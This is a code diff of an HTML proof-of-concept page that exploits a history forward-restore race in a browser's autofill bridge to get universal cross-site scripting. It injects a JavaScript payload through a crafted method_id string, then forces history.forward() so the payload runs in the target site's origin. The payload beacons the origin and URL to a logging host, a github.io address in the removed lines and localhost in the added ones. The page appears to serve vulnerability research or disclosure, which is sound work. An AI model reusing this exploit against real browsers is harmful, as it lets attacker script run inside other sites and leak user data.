@@ -1,75 +1,76 @@
 <!DOCTYPE html>
-<html><head><meta charset="utf-8"><title>r9a-bf</title>
-<style>body{font-family:monospace;background:#202020;color:#9cf;padding:10px;font-size:12px}</style>
+<html><head><meta charset="utf-8"><title>f17</title>
+<style>body{font-family:monospace;background:#202020;color:#9cf;padding:10px;font-size:13px}
+h3{margin:4px 0;color:#fff} button{font-size:16px;padding:12px 24px}</style>
 </head><body>
-<h3>R9A same-tab bridge-delivery race (BFCache forward)</h3>
+<h3>F17 — history forward-restore race → UXSS on example.com</h3>
+<ol style="font-size:12px;color:#ccc">
+<li>This page redirects to <b>https://example.com/</b> in ~1 s.</li>
+<li>Press the browser <b>BACK</b> button once.</li>
+<li>Wait ~2–3 s: the popup alert attributed to <b>example.com</b> appears
+(attacker JS executing in the example.com origin).</li>
+</ol>
+<button id="go">start (auto in 1s)</button>
 <pre id="log"></pre>
 <script>
-var params = new URLSearchParams(location.search);
-var TARGET = params.get('to') || 'https://www.google.com/';
-var ALERT  = params.get('alert') === '1';
-var R      = params.get('r') || '0';
-var ATK = location.origin;
+(function(){
 var T0 = Date.now();
-function log(m){ document.getElementById('log').textContent += '['+(Date.now()-T0)+'ms] '+m+'\n'; }
-function beacon(q){ try{ new Image().src='https://iamnotdisuruhsolat.github.io/bflog?r='+R+'&'+q+'&ts='+Date.now(); }catch(e){} }
-log('r9a_bf at '+ATK+' to='+TARGET+' r='+R+' bridge='+(typeof sbrowserAfBridge));
+function log(m){ try{ document.getElementById('log').textContent += '['+(Date.now()-T0)+'ms] '+m+'\n'; }catch(e){} }
+function beacon(q){ try{ new Image().src='http://127.0.0.1:8000/bflog?r=f17&'+q+'&ts='+Date.now(); }catch(e){} }
 
-var ALERTLINE = ALERT
-  ? "alert('R9A-BFRACE WIN window.origin='+wo+' href='+location.href);"
-  : "";
+// --- params (manual, no URLSearchParams) ---
+var TARGET = 'https://example.com/';
+var m = /[?&]to=([^&]+)/.exec(location.search);
+if (m) { try { TARGET = decodeURIComponent(m[1]); } catch(e){} }
 
+// --- poisoned bridge payload (function-wrapped!) ---
 var PAY =
   "(function(){" +
-  "try{window.__r9exec={cid:'CID',t:performance.now(),ts:Date.now()};}catch(e){}" +
   "var wo=window.origin;" +
-  "try{new Image().src='https://iamnotdisuruhsolat.github.io/bflog?r=RRR&exec=1&cid=CID&at='+encodeURIComponent(wo)+'&href='+encodeURIComponent(location.href)+'&ts='+Date.now();}catch(e){}" +
-  "try{document.title='R9A-'+wo;}catch(e){}" +
-  ALERTLINE +
+  "try{new Image().src='http://127.0.0.1:8000/bflog?r=f17&exec=1&at='+encodeURIComponent(wo)+'&href='+encodeURIComponent(location.href)+'&ts='+Date.now();}catch(e){}" +
+  "try{document.title='F17-'+wo;}catch(e){}" +
+  "try{alert('UXSS PROOF — document.domain='+document.domain+' (attacker JS running in '+wo+')');}catch(e){}" +
   "})()";
-PAY = PAY.replace(/RRR/g, R);
 
-function poisonArg(cid){
-  var p = PAY.replace(/CID/g, cid);
-  return JSON.stringify({ method_id: 'x"),(' + p + ')(),("', flavor: 'email', query: 'a' });
+function poisonArg(){
+  return JSON.stringify({ method_id: 'x"),(' + PAY + ')(),("', flavor: 'email', query: 'a' });
 }
 
 window.addEventListener('pageshow', function(e){
-  log('pageshow persisted='+e.persisted+' __away='+window.__away+' __attacked='+window.__attacked);
+  log('pageshow persisted='+e.persisted+' away='+window.__away+' attacked='+window.__attacked);
   beacon('evt=pageshow&persisted='+e.persisted);
-  if (window.__away && !window.__attacked) { window.__attacked = true; attack(e.persisted); }
+  if (window.__away && !window.__attacked) { window.__attacked = true; attack(); }
 });
 
-function attack(persisted){
-  var t0 = Date.now();
-  window.addEventListener('r9benign', function(){
-    beacon('evt=benign-delivered&ms='+(Date.now()-t0));
-    log('benign delivered +' + (Date.now()-t0) + 'ms origin=' + window.origin);
-  });
-  try { sbrowserAfBridge.getAutofillData(poisonArg('bf'+R)); log('poison bridge called'); }
-  catch(e){ log('poison err '+e); beacon('evt=poison-err'); }
-  try { sbrowserAfBridge.getAutofillData(JSON.stringify({method_id:'r9benign', flavor:'email', query:'a'})); }
-  catch(e){ log('benign err '+e); }
-  beacon('evt=attack-called&persisted='+persisted+'&callts='+t0);
-  log('ATTACK: bridges called at +'+(Date.now()-T0)+'ms, now history.forward()');
-  try { history.forward(); } catch(e){ log('fwd err '+e); }
-  beacon('evt=forward-called&ms='+(Date.now()-t0));
+function attack(){
+  log('ATTACK: calling poisoned bridge, then history.forward()');
+  beacon('evt=attack-called');
+  try { window.sbrowserAfBridge.getAutofillData(poisonArg()); log('bridge called'); }
+  catch(e){ log('bridge error: '+e); beacon('evt=bridge-err'); }
+  try { history.forward(); log('history.forward() issued'); }
+  catch(e){ log('forward error: '+e); }
+  beacon('evt=forward-called');
 }
 
-var sess = sessionStorage.getItem('r9armed');
-if (!sess) {
-  sessionStorage.setItem('r9armed','1');
-  beacon('evt=p1-loaded');
-  setTimeout(function(){
-    window.__away = true;
-    beacon('evt=p1-nav');
-    log('navigating -> '+TARGET);
-    location.href = TARGET;
-  }, 600);
-} else {
-  // full reload path (no BFCache for A) - arm immediately
+document.getElementById('go').onclick = arm;
+var armed = false;
+try { armed = sessionStorage.getItem('f17armed') === '1'; } catch(e){}
+
+function arm(){
+  sessionStorage.setItem('f17armed','1');
   window.__away = true;
-  beacon('evt=p2-reloaded');
+  beacon('evt=armed');
+  log('armed — navigating to '+TARGET+' in 1s (press BACK when it loads)');
+  setTimeout(function(){ location.href = TARGET; }, 1000);
 }
+
+if (!armed) {
+  setTimeout(arm, 1000);   // auto-start
+} else {
+  // returned via BACK after a full reload: arm immediately so pageshow fires the attack
+  window.__away = true;
+  log('returned (reload path) — armed');
+}
+})();
 </script>
 </body></html>
